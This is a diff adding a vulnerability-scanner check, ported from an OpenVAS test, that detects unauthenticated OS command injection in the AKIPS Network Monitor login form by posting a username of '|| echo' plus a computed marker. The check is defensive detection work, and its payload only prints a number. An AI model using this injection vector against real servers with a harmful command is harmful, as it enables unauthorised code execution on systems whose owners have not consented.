@@ -1,0 +1,78 @@
+# AKIPS Network Monitor — OS command injection in the login form (username parameter)
+#
+# The login handler of AKIPS Network Monitor passes the username field to a shell command, so a value such as
+# "|| <command>" runs the command on the server, before any authentication.
+#
+# Detection (QoD 97, intrusive: runs a shell command, writes nothing):
+#   POST / with username=|| echo NOCTIS$((A*B)) (A and B random) must answer with NOCTIS<A*B>, a product only
+#   the shell running on the server can compute.
+#
+# Ported from OpenVAS/Greenbone NVT 2016/gb_akips_network_monitor_rce_03_16.nasl (GPL-2.0-only).
+# Improvement over the NASL: the proof is a computed marker instead of the output of id.
+uid: 564035bf-72cf-45e3-b5bf-c49e95f20f08
+name: "AKIPS Network Monitor login username command injection"
+description: |
+  The login form of AKIPS Network Monitor passes the username to a shell, so an unauthenticated client can run
+  commands on the server.
+
+  This check posts a login whose username is "|| echo" followed by a marker made of the product of two random
+  numbers, computed by the shell. The issue is reported when the reply contains that product, which proves the
+  injected command ran on the server. The command only prints a number.
+cves: []
+severity: high
+category: rce
+confidence_base: 0.30
+tags: [akips, network-monitor, command-injection, rce, intrusive]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  # OpenVAS/Greenbone NASL 2016/gb_akips_network_monitor_rce_03_16.nasl (GPL-2.0-only)
+  - "https://www.akips.com/"
+
+steps:
+  - id: gen-marker
+    action: script
+    store_as: sc
+    code: |
+      let a = rand_int(1000, 9999);
+      let b = rand_int(1000, 9999);
+      #{ a: a, b: b, want: "NOCTIS" + (a * b) }
+
+  - id: init-run
+    action: set_var
+    var_name: run
+    var_value: {status: 0, body: ""}
+
+  - id: inject
+    action: http_request
+    method: POST
+    path: "/"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "username=%7C%7C+echo+NOCTIS%24%28%28{{sc.a}}%2A{{sc.b}}%29%29&password="
+    store_as: run
+
+  - id: verdict
+    action: script
+    store_as: v
+    code: |
+      #{ ok: run.status > 0 && type_of(run.body) == "string" && stridx(run.body, sc.want) >= 0 }
+
+  - id: report
+    action: match
+    source: v.ok
+    pattern: "^true$"
+    condition: "v.ok"
+    on_match:
+      finding:
+        title: "AKIPS Network Monitor login username command injection"
+        description: "A login request whose username is a shell command that prints the product of two random numbers returned that product: the login form of the AKIPS Network Monitor runs the username in a shell, so an unauthenticated client can run commands on the server."
+        remediation: "Update AKIPS Network Monitor to a release that fixes the login handler, and do not expose its web interface to untrusted networks."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "POST / with username=|| echo NOCTIS$((A*B)) returned the computed marker {{sc.want}}"
+      stop: true
